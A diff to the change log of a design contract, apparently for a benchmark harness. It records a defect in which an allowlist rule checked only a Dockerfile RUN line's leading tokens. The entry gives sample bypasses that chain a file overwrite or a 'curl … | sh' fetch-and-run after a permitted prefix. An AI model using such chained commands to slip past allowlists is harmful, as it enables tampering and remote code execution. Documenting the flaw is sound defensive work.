@@ -8,10 +8,10 @@ This document is the contract for E2. It closes every question a worker would
 otherwise improvise on. If a worker needs a decision that is not written here,
 the card is blocked with the missing decision named — the worker does not choose.
 
-**Change log — v1.2 → v1.3** (2026-12-09, card `t_f89fc34d`, branch
-`wt/t_f89fc34d`, `lead` + `qa` sign-off; docs only — no code, no test, no
-fixture, no ops script). One defect, found by `lead` on the round-2 execution
-review of E2a and reproduced with a direct probe of `benchy/onboarding/overlay.py`
+**Change log — v1.2 → v1.3** (2026-12-09, card `t_f89fc34d`, PR #161, `lead` +
+`qa` sign-off; docs only — no code, no test, no fixture, no ops script). One
+defect, found by `lead` on the round-2 execution review of E2a and reproduced
+with a direct probe of `benchy/onboarding/overlay.py`
 at head `59d9f2d`: **rule 12 constrained only a `RUN`'s leading tokens, so any
 shell chain after an allowlisted prefix was expressible** — `RUN pip install foo
 && cp /evil /opt/benchy-harness/x`, `RUN apt-get update && curl … | sh`, and a
